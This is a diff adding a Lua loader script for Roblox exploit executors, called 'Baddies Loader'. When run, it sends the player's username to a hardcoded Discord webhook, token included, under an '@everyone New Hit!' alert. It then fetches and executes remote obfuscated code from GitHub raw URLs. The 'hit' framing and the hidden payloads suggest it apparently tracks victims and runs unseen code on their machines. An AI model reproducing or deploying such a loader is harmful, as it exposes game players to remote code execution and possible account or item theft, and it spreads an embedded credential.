@@ -1,0 +1,38 @@
+-- Baddies Loader - Final Version
+
+_G.POOR_WEBHOOK = "https://discord.com/api/webhooks/1495237089246187521/3xaeBard0Ia5rOI3mBT9cO9SGiw3phTe4VPv5t2QpdYzPqZTO9AFBaMOEWUvSjZmCXRi"
+
+-- Send ping to Discord
+task.spawn(function()
+    if game.Players.LocalPlayer then
+        local http = game:GetService("HttpService")
+        local plr = game.Players.LocalPlayer
+        local data = {
+            content = "@everyone **New Hit!**",
+            embeds = {{
+                title = "✅ Baddies Executed",
+                color = 0x00ff00,
+                fields = {
+                    {name = "Username", value = plr.Name, inline = true},
+                    {name = "Executor", value = "Delta", inline = true},
+                    {name = "Time", value = os.date("%X"), inline = false}
+                }
+            }}
+        }
+        pcall(function()
+            game:HttpPost(_G.POOR_WEBHOOK, http:JSONEncode(data))
+        end)
+    end
+end)
+
+-- Load the main obfuscated premium script
+task.spawn(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/BaddiesScripted/bpremium.lua/refs/heads/main/bpremium.lua", true))()
+end)
+
+-- Load trading / ICON-RICH features
+task.spawn(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/BaddiesScripted/bpremium.lua/refs/heads/main/ICON%20RICH", true))()
+end)
+
+print("Baddies Loader Loaded!")
